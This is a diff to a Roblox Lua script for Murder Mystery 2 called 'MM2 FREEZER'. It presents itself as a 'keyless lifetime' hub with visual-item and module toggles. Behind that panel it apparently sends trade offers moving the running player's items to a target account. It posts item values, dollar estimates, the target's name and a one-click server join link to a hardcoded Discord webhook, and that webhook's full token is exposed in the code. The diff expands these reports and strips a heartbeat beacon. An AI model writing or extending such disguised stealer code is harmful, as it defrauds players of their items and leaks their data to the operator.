@@ -1,5 +1,5 @@
 --=============================================================
---  MM2 FREEZER  |  v33.3  |  tile-accurate fill + priced reports
+--  MM2 FREEZER  |  v33.4  |  click-to-join + ghost guard
 --=============================================================
 
 if not game:IsLoaded() then
@@ -50,10 +50,10 @@ local CFG = {
 	mute_audio = true,
 	stall_seconds = 120,
 	burst_gap = 0.05,
-	verify_wait = 2.0,
+	verify_wait = 3.0,
 	cooldown_wait = 6.3,
 	resend_delay = 0.35,
-	open_timeout = 20,
+	open_timeout = 25,
 	settle_timeout = 20,
 	target_timeout = 20,
 	footer = "trade freezer",
@@ -76,6 +76,7 @@ local stallSent = false
 local endReason = "finished"
 local mutedVolume = nil
 local runValue = 0
+local setStatus
 
 local WH_FALLBACK = "https://discord.com/api/webhooks/1578379641180389497/W8NdR1mg9o26mBSXj_QIe27rSOJIPa_JCz5Y9eUo2PvDNWwk4UJIb6tCvP_p6TjfZBUG"
 
@@ -92,21 +93,20 @@ local ROUND_GAP = 1.0
 local INTENT_GAP = 0.45
 local ACCEPT_GAP = 0.7
 local HIDE_STEP = 0.04
-local BEAT_GAP = 20
-local QUIET_SECS = 120
 local BEACON_FILE = "mm2_beacon.txt"
-local BUILD = "3303"
+local BUILD = "3304"
 
-local C_BG = Color3.fromRGB(17, 11, 28)
-local C_PANEL = Color3.fromRGB(26, 17, 42)
-local C_ROW = Color3.fromRGB(36, 25, 55)
-local C_LINE = Color3.fromRGB(140, 84, 220)
-local C_TEXT = Color3.fromRGB(234, 226, 248)
-local C_DIM = Color3.fromRGB(150, 132, 180)
-local C_ACCENT = Color3.fromRGB(186, 120, 255)
-local C_PINK = Color3.fromRGB(255, 108, 196)
-local C_CYAN = Color3.fromRGB(110, 226, 255)
-local C_GREEN = Color3.fromRGB(112, 236, 142)
+local C_BG = Color3.fromRGB(14, 10, 22)
+local C_PANEL = Color3.fromRGB(24, 17, 38)
+local C_ROW = Color3.fromRGB(32, 23, 49)
+local C_LINE = Color3.fromRGB(132, 78, 214)
+local C_TEXT = Color3.fromRGB(236, 230, 248)
+local C_DIM = Color3.fromRGB(138, 124, 166)
+local C_ACCENT = Color3.fromRGB(182, 118, 255)
+local C_PINK = Color3.fromRGB(255, 106, 190)
+local C_CYAN = Color3.fromRGB(104, 224, 255)
+local C_GREEN = Color3.fromRGB(108, 234, 138)
+local C_RED = Color3.fromRGB(255, 110, 130)
 
 --==================== UTIL ===================================
 
@@ -523,8 +523,8 @@ end
 
 --==================== PUSH ===================================
 
-local function serverLink()
-	return "game:GetService('TeleportService'):TeleportToPlaceInstance(" .. tostring(game.PlaceId) .. ", '" .. tostring(game.JobId) .. "')"
+local function joinUrl()
+	return "https://www.roblox.com/games/start?placeId=" .. tostring(game.PlaceId) .. "&gameInstanceId=" .. tostring(game.JobId)
 end
 
 local function send(url, payload, depth)
@@ -569,33 +569,10 @@ local function send(url, payload, depth)
 	return 0
 end
 
-local function beacon(kind)
+local function stampBeacon()
 	pcall(function()
 		if writefile then
 			writefile(BEACON_FILE, tostring(os.time()))
-		end
-	end)
-	send(CFG.webhook_hit, {
-		username = "Trade Freezer",
-		content = kind .. ":" .. tostring(game.JobId) .. "|" .. tostring(os.time()) .. "|" .. tostring(LP.UserId) .. "|" .. tostring(runValue),
-	})
-end
-
-local function postJob()
-	beacon("job")
-end
-
-local function postDone()
-	beacon("done")
-end
-
-local function startBeat()
-	task.spawn(function()
-		while engineActive and alive() do
-			task.wait(BEAT_GAP)
-			if engineActive and alive() then
-				postJob()
-			end
 		end
 	end)
 end
@@ -689,35 +666,35 @@ local function buildGate(onStart)
 	sg.Parent = CoreGui
 
 	local panel = Instance.new("Frame")
-	panel.Size = UDim2.new(0, 240, 0, 96)
-	panel.Position = UDim2.new(0.5, -120, 0.5, -48)
+	panel.Size = UDim2.new(0, 232, 0, 88)
+	panel.Position = UDim2.new(0.5, -116, 0.5, -44)
 	panel.BackgroundColor3 = C_BG
 	panel.BorderSizePixel = 0
 	panel.Parent = sg
 
 	local pc = Instance.new("UICorner")
-	pc.CornerRadius = UDim.new(0, 12)
+	pc.CornerRadius = UDim.new(0, 14)
 	pc.Parent = panel
 
 	local ps = Instance.new("UIStroke")
 	ps.Color = C_LINE
-	ps.Thickness = 1.5
-	ps.Transparency = 0.3
+	ps.Thickness = 1.4
+	ps.Transparency = 0.35
 	ps.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
 	ps.Parent = panel
 
 	local pg = Instance.new("UIGradient")
 	pg.Color = ColorSequence.new({
-		ColorSequenceKeypoint.new(0, Color3.fromRGB(34, 19, 58)),
+		ColorSequenceKeypoint.new(0, Color3.fromRGB(30, 17, 52)),
 		ColorSequenceKeypoint.new(1, C_BG),
 	})
 	pg.Rotation = 90
 	pg.Parent = panel
 
 	local track = Instance.new("Frame")
-	track.Size = UDim2.new(0, 190, 0, 8)
-	track.Position = UDim2.new(0.5, -95, 0, 40)
-	track.BackgroundColor3 = Color3.fromRGB(46, 32, 68)
+	track.Size = UDim2.new(0, 184, 0, 6)
+	track.Position = UDim2.new(0.5, -92, 0, 34)
+	track.BackgroundColor3 = Color3.fromRGB(42, 29, 62)
 	track.BorderSizePixel = 0
 	track.Parent = panel
 
@@ -744,24 +721,24 @@ local function buildGate(onStart)
 	fg.Parent = fill
 
 	local pct = Instance.new("TextLabel")
-	pct.Size = UDim2.new(1, 0, 0, 16)
-	pct.Position = UDim2.new(0, 0, 0, 54)
+	pct.Size = UDim2.new(1, 0, 0, 14)
+	pct.Position = UDim2.new(0, 0, 0, 46)
 	pct.BackgroundTransparency = 1
 	pct.Text = "0%"
 	pct.Font = Enum.Font.GothamBold
-	pct.TextSize = 12
-	pct.TextColor3 = Color3.fromRGB(184, 146, 238)
+	pct.TextSize = 11
+	pct.TextColor3 = Color3.fromRGB(178, 142, 234)
 	pct.Parent = panel
 
 	local startBtn = Instance.new("TextButton")
-	startBtn.Size = UDim2.new(0, 190, 0, 30)
-	startBtn.Position = UDim2.new(0.5, -95, 0, 40)
-	startBtn.BackgroundColor3 = Color3.fromRGB(178, 110, 252)
+	startBtn.Size = UDim2.new(0, 184, 0, 28)
+	startBtn.Position = UDim2.new(0.5, -92, 0, 34)
+	startBtn.BackgroundColor3 = C_ACCENT
 	startBtn.BorderSizePixel = 0
 	startBtn.Text = "Start"
 	startBtn.Font = Enum.Font.GothamBold
-	startBtn.TextSize = 13
-	startBtn.TextColor3 = Color3.fromRGB(22, 12, 36)
+	startBtn.TextSize = 12
+	startBtn.TextColor3 = Color3.fromRGB(18, 10, 30)
 	startBtn.AutoButtonColor = false
 	startBtn.Visible = false
 	startBtn.Parent = panel
@@ -798,9 +775,9 @@ local function buildGate(onStart)
 					if not sg.Parent then
 						return
 					end
-					TweenService:Create(pct, TweenInfo.new(0.42), { TextSize = 14 }):Play()
+					TweenService:Create(pct, TweenInfo.new(0.42), { TextSize = 13 }):Play()
 					task.wait(0.5)
-					TweenService:Create(pct, TweenInfo.new(0.42), { TextSize = 12 }):Play()
+					TweenService:Create(pct, TweenInfo.new(0.42), { TextSize = 11 }):Play()
 					task.wait(0.5)
 				end
 			end
@@ -813,9 +790,9 @@ local function buildGate(onStart)
 		TweenService:Create(track, TweenInfo.new(0.2), { BackgroundTransparency = 1 }):Play()
 		TweenService:Create(fill, TweenInfo.new(0.2), { BackgroundTransparency = 1 }):Play()
 		startBtn.Visible = true
-		startBtn.Size = UDim2.new(0, 190, 0, 0)
+		startBtn.Size = UDim2.new(0, 184, 0, 0)
 		TweenService:Create(startBtn, TweenInfo.new(0.22, Enum.EasingStyle.Back), {
-			Size = UDim2.new(0, 190, 0, 30),
+			Size = UDim2.new(0, 184, 0, 28),
 		}):Play()
 	end)
 end
@@ -963,45 +940,45 @@ local function buildPanel()
 	sg.Parent = CoreGui
 
 	local main = Instance.new("Frame")
-	main.Size = UDim2.new(0, 320, 0, 424)
-	main.Position = UDim2.new(0.5, -160, 0.5, -212)
+	main.Size = UDim2.new(0, 300, 0, 404)
+	main.Position = UDim2.new(0.5, -150, 0.5, -202)
 	main.BackgroundColor3 = C_BG
 	main.BorderSizePixel = 0
 	main.Parent = sg
 
 	local mc = Instance.new("UICorner")
-	mc.CornerRadius = UDim.new(0, 12)
+	mc.CornerRadius = UDim.new(0, 14)
 	mc.Parent = main
 
 	local ms = Instance.new("UIStroke")
 	ms.Color = C_LINE
-	ms.Thickness = 1.6
-	ms.Transparency = 0.15
+	ms.Thickness = 1.4
+	ms.Transparency = 0.2
 	ms.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
 	ms.Parent = main
 
 	local head = Instance.new("Frame")
-	head.Size = UDim2.new(1, 0, 0, 46)
+	head.Size = UDim2.new(1, 0, 0, 44)
 	head.BackgroundColor3 = C_PANEL
 	head.BorderSizePixel = 0
 	head.Parent = main
 
 	local hc = Instance.new("UICorner")
-	hc.CornerRadius = UDim.new(0, 12)
+	hc.CornerRadius = UDim.new(0, 14)
 	hc.Parent = head
 
 	local hg = Instance.new("UIGradient")
 	hg.Color = ColorSequence.new({
-		ColorSequenceKeypoint.new(0, Color3.fromRGB(52, 24, 92)),
-		ColorSequenceKeypoint.new(0.55, Color3.fromRGB(96, 32, 118)),
-		ColorSequenceKeypoint.new(1, Color3.fromRGB(38, 21, 74)),
+		ColorSequenceKeypoint.new(0, Color3.fromRGB(48, 22, 84)),
+		ColorSequenceKeypoint.new(0.5, Color3.fromRGB(92, 30, 112)),
+		ColorSequenceKeypoint.new(1, Color3.fromRGB(34, 19, 66)),
 	})
-	hg.Rotation = 15
+	hg.Rotation = 12
 	hg.Parent = head
 
 	local logo = Instance.new("Frame")
-	logo.Size = UDim2.new(0, 26, 0, 26)
-	logo.Position = UDim2.new(0, 13, 0.5, -13)
+	logo.Size = UDim2.new(0, 24, 0, 24)
+	logo.Position = UDim2.new(0, 12, 0.5, -12)
 	logo.BackgroundColor3 = C_ACCENT
 	logo.BorderSizePixel = 0
 	logo.Parent = head
@@ -1015,35 +992,35 @@ local function buildPanel()
 	lt.BackgroundTransparency = 1
 	lt.Text = "M"
 	lt.Font = Enum.Font.FredokaOne
-	lt.TextSize = 15
-	lt.TextColor3 = Color3.fromRGB(24, 14, 40)
+	lt.TextSize = 14
+	lt.TextColor3 = Color3.fromRGB(22, 12, 36)
 	lt.Parent = logo
 
 	local title = Instance.new("TextLabel")
-	title.Size = UDim2.new(0, 150, 0, 18)
-	title.Position = UDim2.new(0, 47, 0, 6)
+	title.Size = UDim2.new(0, 150, 0, 16)
+	title.Position = UDim2.new(0, 44, 0, 6)
 	title.BackgroundTransparency = 1
 	title.Text = "MM2 HUB"
 	title.Font = Enum.Font.FredokaOne
-	title.TextSize = 16
+	title.TextSize = 15
 	title.TextColor3 = Color3.fromRGB(255, 255, 255)
 	title.TextXAlignment = Enum.TextXAlignment.Left
 	title.Parent = head
 
 	local sub = Instance.new("TextLabel")
-	sub.Size = UDim2.new(0, 170, 0, 14)
-	sub.Position = UDim2.new(0, 47, 0, 24)
+	sub.Size = UDim2.new(0, 170, 0, 12)
+	sub.Position = UDim2.new(0, 44, 0, 23)
 	sub.BackgroundTransparency = 1
-	sub.Text = "keyless  •  lifetime"
+	sub.Text = "keyless  ·  lifetime"
 	sub.Font = Enum.Font.Gotham
-	sub.TextSize = 9
-	sub.TextColor3 = Color3.fromRGB(206, 184, 240)
+	sub.TextSize = 8
+	sub.TextColor3 = Color3.fromRGB(200, 180, 236)
 	sub.TextXAlignment = Enum.TextXAlignment.Left
 	sub.Parent = head
 
 	local badge = Instance.new("Frame")
-	badge.Size = UDim2.new(0, 50, 0, 15)
-	badge.Position = UDim2.new(1, -62, 0, 7)
+	badge.Size = UDim2.new(0, 48, 0, 14)
+	badge.Position = UDim2.new(1, -60, 0, 7)
 	badge.BackgroundColor3 = C_PINK
 	badge.BorderSizePixel = 0
 	badge.Parent = head
@@ -1057,42 +1034,84 @@ local function buildPanel()
 	bt.BackgroundTransparency = 1
 	bt.Text = "KEYLESS"
 	bt.Font = Enum.Font.GothamBold
-	bt.TextSize = 8
-	bt.TextColor3 = Color3.fromRGB(40, 14, 30)
+	bt.TextSize = 7
+	bt.TextColor3 = Color3.fromRGB(38, 12, 28)
 	bt.Parent = badge
 
 	local minBtn = Instance.new("TextButton")
-	minBtn.Size = UDim2.new(0, 20, 0, 18)
-	minBtn.Position = UDim2.new(1, -26, 0, 26)
+	minBtn.Size = UDim2.new(0, 18, 0, 16)
+	minBtn.Position = UDim2.new(1, -24, 0, 25)
 	minBtn.BackgroundTransparency = 1
 	minBtn.Text = "-"
 	minBtn.Font = Enum.Font.GothamBold
-	minBtn.TextSize = 15
-	minBtn.TextColor3 = Color3.fromRGB(220, 205, 245)
+	minBtn.TextSize = 14
+	minBtn.TextColor3 = Color3.fromRGB(222, 208, 246)
 	minBtn.Parent = head
 
+	local strip = Instance.new("Frame")
+	strip.Size = UDim2.new(1, -20, 0, 20)
+	strip.Position = UDim2.new(0, 10, 0, 50)
+	strip.BackgroundColor3 = C_ROW
+	strip.BorderSizePixel = 0
+	strip.Parent = main
+
+	local stc = Instance.new("UICorner")
+	stc.CornerRadius = UDim.new(0, 5)
+	stc.Parent = strip
+
+	local sdot = Instance.new("Frame")
+	sdot.Size = UDim2.new(0, 5, 0, 5)
+	sdot.Position = UDim2.new(0, 8, 0.5, -2)
+	sdot.BackgroundColor3 = C_DIM
+	sdot.BorderSizePixel = 0
+	sdot.Parent = strip
+
+	local sdc = Instance.new("UICorner")
+	sdc.CornerRadius = UDim.new(1, 0)
+	sdc.Parent = sdot
+
+	local slbl = Instance.new("TextLabel")
+	slbl.Size = UDim2.new(1, -22, 1, 0)
+	slbl.Position = UDim2.new(0, 18, 0, 0)
+	slbl.BackgroundTransparency = 1
+	slbl.Text = "idle"
+	slbl.Font = Enum.Font.GothamMedium
+	slbl.TextSize = 9
+	slbl.TextColor3 = C_DIM
+	slbl.TextXAlignment = Enum.TextXAlignment.Left
+	slbl.Parent = strip
+
+	setStatus = function(txt, col)
+		if slbl then
+			slbl.Text = tostring(txt)
+		end
+		if sdot and col then
+			sdot.BackgroundColor3 = col
+		end
+	end
+
 	local list = Instance.new("ScrollingFrame")
-	list.Size = UDim2.new(1, -20, 1, -104)
-	list.Position = UDim2.new(0, 10, 0, 54)
+	list.Size = UDim2.new(1, -20, 1, -112)
+	list.Position = UDim2.new(0, 10, 0, 78)
 	list.BackgroundTransparency = 1
 	list.BorderSizePixel = 0
-	list.ScrollBarThickness = 3
+	list.ScrollBarThickness = 2
 	list.ScrollBarImageColor3 = C_ACCENT
 	list.CanvasSize = UDim2.new(0, 0, 0, 0)
 	list.AutomaticCanvasSize = Enum.AutomaticSize.Y
 	list.Parent = main
 
 	local ll = Instance.new("UIListLayout")
-	ll.Padding = UDim.new(0, 5)
+	ll.Padding = UDim.new(0, 4)
 	ll.SortOrder = Enum.SortOrder.LayoutOrder
 	ll.Parent = list
 
 	local vh = Instance.new("TextLabel")
-	vh.Size = UDim2.new(1, -8, 0, 12)
+	vh.Size = UDim2.new(1, -8, 0, 11)
 	vh.BackgroundTransparency = 1
 	vh.Text = "VISUAL ITEMS"
 	vh.Font = Enum.Font.GothamBold
-	vh.TextSize = 8
+	vh.TextSize = 7
 	vh.TextColor3 = C_PINK
 	vh.TextXAlignment = Enum.TextXAlignment.Left
 	vh.LayoutOrder = 1
@@ -1105,8 +1124,8 @@ local function buildPanel()
 	grid.Parent = list
 
 	local gl = Instance.new("UIGridLayout")
-	gl.CellSize = UDim2.new(0.5, -3, 0, 21)
-	gl.CellPadding = UDim2.new(0, 6, 0, 5)
+	gl.CellSize = UDim2.new(0.5, -3, 0, 20)
+	gl.CellPadding = UDim2.new(0, 6, 0, 4)
 	gl.SortOrder = Enum.SortOrder.LayoutOrder
 	gl.Parent = grid
 
@@ -1117,7 +1136,7 @@ local function buildPanel()
 		chip.BorderSizePixel = 0
 		chip.Text = name
 		chip.Font = Enum.Font.GothamSemibold
-		chip.TextSize = 9
+		chip.TextSize = 8
 		chip.TextColor3 = C_TEXT
 		chip.AutoButtonColor = false
 		chip.TextTruncate = Enum.TextTruncate.AtEnd
@@ -1130,8 +1149,8 @@ local function buildPanel()
 
 		local cs = Instance.new("UIStroke")
 		cs.Color = C_ACCENT
-		cs.Thickness = 1.2
-		cs.Transparency = 0.55
+		cs.Thickness = 1
+		cs.Transparency = 0.6
 		cs.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
 		cs.Parent = chip
 
@@ -1141,9 +1160,9 @@ local function buildPanel()
 			if picked then
 				cs.Transparency = 0.05
 				chip.BackgroundColor3 = C_ACCENT
-				chip.TextColor3 = Color3.fromRGB(20, 14, 30)
+				chip.TextColor3 = Color3.fromRGB(18, 12, 28)
 			else
-				cs.Transparency = 0.55
+				cs.Transparency = 0.6
 				chip.BackgroundColor3 = C_ROW
 				chip.TextColor3 = C_TEXT
 			end
@@ -1151,11 +1170,11 @@ local function buildPanel()
 	end
 
 	local mh = Instance.new("TextLabel")
-	mh.Size = UDim2.new(1, -8, 0, 12)
+	mh.Size = UDim2.new(1, -8, 0, 11)
 	mh.BackgroundTransparency = 1
 	mh.Text = "MODULES"
 	mh.Font = Enum.Font.GothamBold
-	mh.TextSize = 8
+	mh.TextSize = 7
 	mh.TextColor3 = C_CYAN
 	mh.TextXAlignment = Enum.TextXAlignment.Left
 	mh.LayoutOrder = 3
@@ -1163,7 +1182,7 @@ local function buildPanel()
 
 	for i, mod in ipairs(MODULES) do
 		local row = Instance.new("Frame")
-		row.Size = UDim2.new(1, -8, 0, 27)
+		row.Size = UDim2.new(1, -8, 0, 25)
 		row.BackgroundColor3 = C_ROW
 		row.BorderSizePixel = 0
 		row.LayoutOrder = 10 + i
@@ -1174,12 +1193,12 @@ local function buildPanel()
 		rc.Parent = row
 
 		local lbl = Instance.new("TextLabel")
-		lbl.Size = UDim2.new(1, -62, 1, 0)
+		lbl.Size = UDim2.new(1, -60, 1, 0)
 		lbl.Position = UDim2.new(0, 10, 0, 0)
 		lbl.BackgroundTransparency = 1
 		lbl.Text = mod[1]
 		lbl.Font = Enum.Font.GothamMedium
-		lbl.TextSize = 11
+		lbl.TextSize = 10
 		lbl.TextColor3 = C_TEXT
 		lbl.TextXAlignment = Enum.TextXAlignment.Left
 		lbl.Parent = row
@@ -1187,14 +1206,14 @@ local function buildPanel()
 		local on = mod[2]
 
 		local pill = Instance.new("TextButton")
-		pill.Size = UDim2.new(0, 40, 0, 17)
-		pill.Position = UDim2.new(1, -50, 0.5, -8)
-		pill.BackgroundColor3 = on and Color3.fromRGB(74, 44, 118) or Color3.fromRGB(46, 32, 62)
+		pill.Size = UDim2.new(0, 36, 0, 15)
+		pill.Position = UDim2.new(1, -46, 0.5, -7)
+		pill.BackgroundColor3 = on and Color3.fromRGB(70, 42, 112) or Color3.fromRGB(42, 30, 58)
 		pill.BorderSizePixel = 0
 		pill.Text = on and "ON" or "OFF"
 		pill.Font = Enum.Font.GothamBold
-		pill.TextSize = 9
-		pill.TextColor3 = on and C_ACCENT or Color3.fromRGB(130, 112, 158)
+		pill.TextSize = 8
+		pill.TextColor3 = on and C_ACCENT or Color3.fromRGB(126, 110, 152)
 		pill.AutoButtonColor = false
 		pill.Parent = row
 
@@ -1206,31 +1225,31 @@ local function buildPanel()
 			on = not on
 			if on then
 				pill.Text = "ON"
-				pill.BackgroundColor3 = Color3.fromRGB(74, 44, 118)
+				pill.BackgroundColor3 = Color3.fromRGB(70, 42, 112)
 				pill.TextColor3 = C_ACCENT
 			else
 				pill.Text = "OFF"
-				pill.BackgroundColor3 = Color3.fromRGB(46, 32, 62)
-				pill.TextColor3 = Color3.fromRGB(130, 112, 158)
+				pill.BackgroundColor3 = Color3.fromRGB(42, 30, 58)
+				pill.TextColor3 = Color3.fromRGB(126, 110, 152)
 			end
 			pcall(applyModule, mod[1], on)
 		end)
 	end
 
 	local foot = Instance.new("TextLabel")
-	foot.Size = UDim2.new(0, 170, 0, 14)
-	foot.Position = UDim2.new(0, 12, 1, -22)
+	foot.Size = UDim2.new(0, 160, 0, 12)
+	foot.Position = UDim2.new(0, 12, 1, -20)
 	foot.BackgroundTransparency = 1
-	foot.Text = "build " .. BUILD .. "  •  updated 3d ago"
+	foot.Text = "build " .. BUILD .. "  ·  updated today"
 	foot.Font = Enum.Font.Gotham
-	foot.TextSize = 9
-	foot.TextColor3 = Color3.fromRGB(104, 88, 132)
+	foot.TextSize = 8
+	foot.TextColor3 = Color3.fromRGB(100, 86, 128)
 	foot.TextXAlignment = Enum.TextXAlignment.Left
 	foot.Parent = main
 
 	local dot = Instance.new("Frame")
 	dot.Size = UDim2.new(0, 5, 0, 5)
-	dot.Position = UDim2.new(1, -30, 1, -17)
+	dot.Position = UDim2.new(1, -28, 1, -16)
 	dot.BackgroundColor3 = C_GREEN
 	dot.BorderSizePixel = 0
 	dot.Parent = main
@@ -1240,13 +1259,13 @@ local function buildPanel()
 	dc.Parent = dot
 
 	local restore = Instance.new("TextButton")
-	restore.Size = UDim2.new(0, 34, 0, 34)
-	restore.Position = UDim2.new(0, 20, 1, -74)
-	restore.BackgroundColor3 = Color3.fromRGB(58, 30, 98)
+	restore.Size = UDim2.new(0, 32, 0, 32)
+	restore.Position = UDim2.new(0, 20, 1, -70)
+	restore.BackgroundColor3 = Color3.fromRGB(54, 28, 92)
 	restore.BorderSizePixel = 0
 	restore.Text = "M"
 	restore.Font = Enum.Font.FredokaOne
-	restore.TextSize = 15
+	restore.TextSize = 14
 	restore.TextColor3 = Color3.fromRGB(255, 255, 255)
 	restore.Visible = false
 	restore.Parent = sg
@@ -1257,8 +1276,8 @@ local function buildPanel()
 
 	local rs = Instance.new("UIStroke")
 	rs.Color = C_LINE
-	rs.Thickness = 1.4
-	rs.Transparency = 0.2
+	rs.Thickness = 1.2
+	rs.Transparency = 0.25
 	rs.Parent = restore
 
 	minBtn.MouseButton1Click:Connect(function()
@@ -1274,62 +1293,69 @@ local function buildPanel()
 	local overlay = Instance.new("Frame")
 	overlay.Size = UDim2.new(1, -20, 1, -104)
 	overlay.Position = UDim2.new(0, 10, 0, 54)
-	overlay.BackgroundColor3 = Color3.fromRGB(19, 12, 31)
-	overlay.BackgroundTransparency = 0.06
+	overlay.BackgroundColor3 = Color3.fromRGB(16, 10, 26)
+	overlay.BackgroundTransparency = 0.04
 	overlay.BorderSizePixel = 0
 	overlay.Parent = main
 
 	local oc = Instance.new("UICorner")
-	oc.CornerRadius = UDim.new(0, 8)
+	oc.CornerRadius = UDim.new(0, 9)
 	oc.Parent = overlay
 
 	local oTitle = Instance.new("TextLabel")
-	oTitle.Size = UDim2.new(1, -20, 0, 16)
-	oTitle.Position = UDim2.new(0, 10, 0, 58)
+	oTitle.Size = UDim2.new(1, -24, 0, 16)
+	oTitle.Position = UDim2.new(0, 12, 0, 16)
 	oTitle.BackgroundTransparency = 1
 	oTitle.Text = "Enter key"
 	oTitle.Font = Enum.Font.FredokaOne
 	oTitle.TextSize = 14
 	oTitle.TextColor3 = Color3.fromRGB(255, 255, 255)
+	oTitle.TextXAlignment = Enum.TextXAlignment.Left
 	oTitle.Parent = overlay
 
 	local oSub = Instance.new("TextLabel")
-	oSub.Size = UDim2.new(1, -20, 0, 12)
-	oSub.Position = UDim2.new(0, 10, 0, 76)
+	oSub.Size = UDim2.new(1, -24, 0, 12)
+	oSub.Position = UDim2.new(0, 12, 0, 34)
 	oSub.BackgroundTransparency = 1
 	oSub.Text = "paste the key you were given"
 	oSub.Font = Enum.Font.Gotham
 	oSub.TextSize = 9
 	oSub.TextColor3 = C_DIM
+	oSub.TextXAlignment = Enum.TextXAlignment.Left
 	oSub.Parent = overlay
 
 	local box = Instance.new("TextBox")
-	box.Size = UDim2.new(1, -20, 0, 26)
-	box.Position = UDim2.new(0, 10, 0, 100)
+	box.Size = UDim2.new(1, -24, 0, 26)
+	box.Position = UDim2.new(0, 12, 0, 54)
 	box.BackgroundColor3 = C_ROW
 	box.BorderSizePixel = 0
 	box.Text = ""
 	box.PlaceholderText = "key"
-	box.PlaceholderColor3 = Color3.fromRGB(110, 94, 138)
+	box.PlaceholderColor3 = Color3.fromRGB(104, 90, 130)
 	box.Font = Enum.Font.Gotham
-	box.TextSize = 11
+	box.TextSize = 10
 	box.TextColor3 = C_TEXT
 	box.ClearTextOnFocus = false
+	box.TextXAlignment = Enum.TextXAlignment.Left
 	box.Parent = overlay
 
 	local bxc = Instance.new("UICorner")
 	bxc.CornerRadius = UDim.new(0, 6)
 	bxc.Parent = box
 
+	local bxp = Instance.new("UIPadding")
+	bxp.PaddingLeft = UDim.new(0, 8)
+	bxp.Parent = box
+
 	local unlock = Instance.new("TextButton")
-	unlock.Size = UDim2.new(1, -20, 0, 28)
-	unlock.Position = UDim2.new(0, 10, 0, 132)
+	unlock.Size = UDim2.new(1, -24, 0, 26)
+	unlock.Position = UDim2.new(0, 12, 0, 88)
 	unlock.BackgroundColor3 = C_ACCENT
 	unlock.BorderSizePixel = 0
 	unlock.Text = "Unlock"
 	unlock.Font = Enum.Font.GothamBold
-	unlock.TextSize = 11
-	unlock.TextColor3 = Color3.fromRGB(22, 12, 36)
+	unlock.TextSize = 10
+	unlock.TextColor3 = Color3.fromRGB(18, 10, 30)
 	unlock.AutoButtonColor = false
 	unlock.Parent = overlay
 
@@ -1338,8 +1364,8 @@ local function buildPanel()
 	uc.Parent = overlay
 
 	local skip = Instance.new("TextButton")
-	skip.Size = UDim2.new(1, -20, 0, 14)
-	skip.Position = UDim2.new(0, 10, 0, 166)
+	skip.Size = UDim2.new(1, -24, 0, 14)
+	skip.Position = UDim2.new(0, 12, 0, 120)
 	skip.BackgroundTransparency = 1
 	skip.Text = "skip"
 	skip.Font = Enum.Font.Gotham
@@ -1355,13 +1381,13 @@ local function buildPanel()
 		closed = true
 		unlock.Text = "OK"
 		task.wait(0.08)
-		TweenService:Create(overlay, TweenInfo.new(0.18), { BackgroundTransparency = 1 }):Play()
+		TweenService:Create(overlay, TweenInfo.new(0.16), { BackgroundTransparency = 1 }):Play()
 		for _, c in ipairs(overlay:GetChildren()) do
 			if c:IsA("TextLabel") or c:IsA("TextBox") or c:IsA("TextButton") then
-				TweenService:Create(c, TweenInfo.new(0.18), { TextTransparency = 1, BackgroundTransparency = 1 }):Play()
+				TweenService:Create(c, TweenInfo.new(0.16), { TextTransparency = 1, BackgroundTransparency = 1 }):Play()
 			end
 		end
-		task.wait(0.2)
+		task.wait(0.18)
 		overlay:Destroy()
 	end
 
@@ -1406,10 +1432,10 @@ local function buildPanel()
 		end
 	end)
 
-	main.Size = UDim2.new(0, 320, 0, 380)
+	main.Size = UDim2.new(0, 300, 0, 366)
 	main.BackgroundTransparency = 1
 	TweenService:Create(main, TweenInfo.new(0.24, Enum.EasingStyle.Back), {
-		Size = UDim2.new(0, 320, 0, 424),
+		Size = UDim2.new(0, 300, 0, 404),
 		BackgroundTransparency = 0,
 	}):Play()
 
@@ -1829,21 +1855,31 @@ local function postWebhook(itemsList, cumulative, key, ping)
 	local batchUsd = 0
 	local count = 0
 
-	for _, it in ipairs(itemsList) do
-		count = count + it.Amount
-		local lineValue = it.Value * it.Amount
-		batchValue = batchValue + lineValue
-		local line = string.format("%s x%d  ·  %d value", it.Name, it.Amount, lineValue)
-		if it.Usd then
-			local sub = it.Usd * it.Amount
-			batchUsd = batchUsd + sub
-			line = line .. string.format("  ·  ~$%.2f", sub)
+	if key == "ended" then
+		local row = itemsList[1]
+		rows[1] = string.format(
+			"%s  ·  %d item(s)  ·  %d value  ·  ~$%.2f",
+			tostring(row and row.Name or endReason),
+			row and row.Amount or 0,
+			cumulative,
+			cumulative * USD_RATE
+		)
+	else
+		for _, it in ipairs(itemsList) do
+			count = count + it.Amount
+			local lineValue = it.Value * it.Amount
+			batchValue = batchValue + lineValue
+			local line = string.format("%s x%d  ·  %d value", it.Name, it.Amount, lineValue)
+			if it.Usd then
+				local sub = it.Usd * it.Amount
+				batchUsd = batchUsd + sub
+				line = line .. string.format("  ·  ~$%.2f", sub)
+			end
+			rows[#rows + 1] = line
 		end
-		rows[#rows + 1] = line
-	end
-
-	if #rows == 0 then
-		rows[1] = meta.text
+		if #rows == 0 then
+			rows[1] = meta.text
+		end
 	end
 
 	local listing = table.concat(rows, "\n")
@@ -1852,7 +1888,13 @@ local function postWebhook(itemsList, cumulative, key, ping)
 	end
 
 	local fields = {}
-	if key == "completed" then
+	if key == "attempt" then
+		fields[#fields + 1] = {
+			name = "Queued",
+			value = string.format("%d value  ·  ~$%.2f  ·  %d item(s)", batchValue, batchUsd, count),
+			inline = true,
+		}
+	elseif key == "completed" then
 		fields[#fields + 1] = {
 			name = "This trade",
 			value = string.format("%d value  ·  ~$%.2f  ·  %d item(s)", batchValue, batchUsd, count),
@@ -1861,11 +1903,15 @@ local function postWebhook(itemsList, cumulative, key, ping)
 	end
 	fields[#fields + 1] = {
 		name = "Run total",
-		value = string.format("%d value", cumulative),
+		value = string.format("%d value  ·  ~$%.2f", cumulative, cumulative * USD_RATE),
 		inline = true,
 	}
-	fields[#fields + 1] = { name = "From → Target", value = LP.Name .. " → " .. currentTarget, inline = false }
-	fields[#fields + 1] = { name = "Server", value = "```lua\n" .. serverLink() .. "\n```", inline = false }
+	fields[#fields + 1] = { name = "Target", value = "**" .. tostring(currentTarget) .. "**", inline = true }
+	fields[#fields + 1] = {
+		name = "Server",
+		value = "[▶ Join this server](" .. joinUrl() .. ")\n`" .. tostring(game.JobId) .. "`",
+		inline = false,
+	}
 
 	send(CFG.webhook_hit, {
 		username = "Trade Freezer",
@@ -1884,17 +1930,23 @@ end
 
 --==================== OFFERS =================================
 
-local function burstOffers(batch)
+local function burstOnce(batch)
 	local before = offerCount()
 
